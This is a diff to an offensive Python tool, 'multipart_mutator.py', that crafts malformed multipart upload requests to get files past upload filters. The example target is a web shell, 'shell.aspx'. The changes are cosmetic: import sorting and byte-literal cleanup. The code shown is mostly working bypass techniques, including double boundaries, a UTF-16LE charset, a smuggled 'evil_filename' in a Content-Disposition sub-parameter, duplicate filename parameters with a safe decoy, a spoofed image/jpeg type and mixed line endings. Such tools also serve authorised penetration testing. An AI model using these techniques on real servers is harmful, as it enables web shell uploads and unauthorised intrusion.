@@ -11,14 +11,12 @@ Usage:
   tools/multipart_mutator.py --file ./shell.aspx --field file \
     --techniques boundary-simple,double-boundary,charset-utf16le
 """
-import sys
-import os
-import json
 import argparse
-import urllib.request
+import json
+import sys
 import urllib.error
+import urllib.request
 from pathlib import Path
-
 
 CRLF = b"\r\n"
 LF = b"\n"
@@ -49,7 +47,7 @@ def double_boundary(file_bytes: bytes, filename: str, field: str) -> tuple[bytes
     inner = "y"
     body = (
         f"--{outer}\r\n".encode() +
-        f'Content-Disposition: form-data; name="dummy"\r\n\r\n1\r\n'.encode() +
+        b'Content-Disposition: form-data; name="dummy"\r\n\r\n1\r\n' +
         f"--{outer}\r\n".encode() +
         f"--{inner}\r\n".encode() +
         _part_headers(field, filename) +
@@ -71,7 +69,7 @@ def charset_utf16le(file_bytes: bytes, filename: str, field: str) -> tuple[bytes
     body = (
         f"--{bnd}\r\n".encode() +
         f'Content-Disposition: form-data; name="{field}"; filename="{filename}"\r\n'.encode() +
-        f"Content-Type: text/plain; charset=utf-16le\r\n\r\n".encode() +
+        b"Content-Type: text/plain; charset=utf-16le\r\n\r\n" +
         utf16_bytes + CRLF +
         f"--{bnd}--\r\n".encode()
     )
@@ -98,7 +96,7 @@ def disposition_subparam_injection(file_bytes: bytes, filename: str, field: str)
     body = (
         f"--{bnd}\r\n".encode() +
         f'Content-Disposition: form-data; name="{field}"; x=filename="{evil_filename}"\r\n'.encode() +
-        f"Content-Type: application/octet-stream\r\n\r\n".encode() +
+        b"Content-Type: application/octet-stream\r\n\r\n" +
         file_bytes + CRLF +
         f"--{bnd}--\r\n".encode()
     )
@@ -127,7 +125,7 @@ def per_part_image_type(file_bytes: bytes, filename: str, field: str) -> tuple[b
     body = (
         f"--{bnd}\r\n".encode() +
         f'Content-Disposition: form-data; name="{field}"; filename="{filename}"\r\n'.encode() +
-        f"Content-Type: image/jpeg\r\n\r\n".encode() +
+        b"Content-Type: image/jpeg\r\n\r\n" +
         file_bytes + CRLF +
         f"--{bnd}--\r\n".encode()
     )
@@ -140,7 +138,7 @@ def crlf_lf_mix(file_bytes: bytes, filename: str, field: str) -> tuple[bytes, st
     body = (
         f"--{bnd}\n".encode() +
         f'Content-Disposition: form-data; name="{field}"; filename="{filename}"\n'.encode() +
-        f"Content-Type: application/octet-stream\n\n".encode() +
+        b"Content-Type: application/octet-stream\n\n" +
         file_bytes + LF +
         f"--{bnd}--\n".encode()
     )
@@ -166,7 +164,7 @@ def duplicate_filename_param(file_bytes: bytes, filename: str, field: str) -> tu
     body = (
         f"--{bnd}\r\n".encode() +
         f'Content-Disposition: form-data; name="{field}"; filename="{safe_name}"; filename="{filename}"\r\n'.encode() +
-        f"Content-Type: application/octet-stream\r\n\r\n".encode() +
+        b"Content-Type: application/octet-stream\r\n\r\n" +
         file_bytes + CRLF +
         f"--{bnd}--\r\n".encode()
     )
